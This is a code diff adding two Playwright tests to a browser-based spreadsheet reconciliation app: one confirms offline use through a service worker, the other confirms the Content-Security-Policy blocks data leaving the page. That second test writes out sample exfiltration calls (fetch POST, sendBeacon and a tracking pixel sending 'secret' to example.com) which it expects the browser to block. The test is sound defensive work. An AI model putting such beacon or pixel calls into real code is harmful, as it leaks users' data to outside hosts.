@@ -189,3 +189,37 @@ test("refuses a PDF with advice", async ({ page }) => {
   await page.getByTestId("input-a").setInputFiles({ name: "statement.pdf", mimeType: "application/pdf", buffer: Buffer.from("%PDF-1.7\n%...") });
   await expect(page.getByTestId("drop-a").getByRole("alert")).toContainText("Download the statement or report as Excel or CSV");
 });
+
+test("the browser itself refuses connections to other sites", async ({ page }) => {
+  await page.goto("/app/");
+  const policy = await page.locator('meta[http-equiv="Content-Security-Policy"]').getAttribute("content");
+  expect(policy).toContain("connect-src 'self'");
+  const blocked = await page.evaluate(
+    () =>
+      new Promise<string[]>((resolve) => {
+        const seen: string[] = [];
+        document.addEventListener("securitypolicyviolation", (e) => seen.push(e.effectiveDirective));
+        fetch("https://example.com/upload", { method: "POST", body: "secret" }).catch(() => undefined);
+        navigator.sendBeacon("https://example.com/beacon", "secret");
+        new Image().src = "https://example.com/pixel.png?secret";
+        setTimeout(() => resolve([...new Set(seen)].sort()), 1500);
+      }),
+  );
+  expect(blocked).toEqual(["connect-src", "img-src"]);
+});
+
+test("opens and works with no connection after the first visit", async ({ page, context }) => {
+  const errors = trackErrors(page);
+  await page.goto("/app/?preset=payments-invoices");
+  await page.evaluate(() => navigator.serviceWorker.ready);
+  await page.reload();
+  await expect.poll(() => page.evaluate(() => !!navigator.serviceWorker.controller)).toBe(true);
+  await context.setOffline(true);
+  await page.goto("/app/?preset=bank-reconciliation&sample=1");
+  await expect(page.getByTestId("drop-b")).toContainText("Read as HTML table saved as .xls");
+  await page.getByTestId("run").click();
+  await expect(page.getByTestId("results-grid")).toBeVisible();
+  await page.goto("/privacy/");
+  await expect(page.getByRole("heading", { level: 1 })).toContainText("Privacy");
+  expect(errors.filter((e) => !/ERR_INTERNET_DISCONNECTED|Failed to load resource/.test(e))).toEqual([]);
+});
